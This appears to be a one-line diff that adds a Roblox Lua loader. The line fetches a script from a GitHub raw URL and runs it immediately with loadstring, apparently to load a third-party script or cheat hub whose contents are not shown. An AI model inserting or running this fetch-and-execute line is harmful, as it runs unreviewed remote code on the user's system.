@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/tobiiyeuem/source/refs/heads/main/main.lua"))()
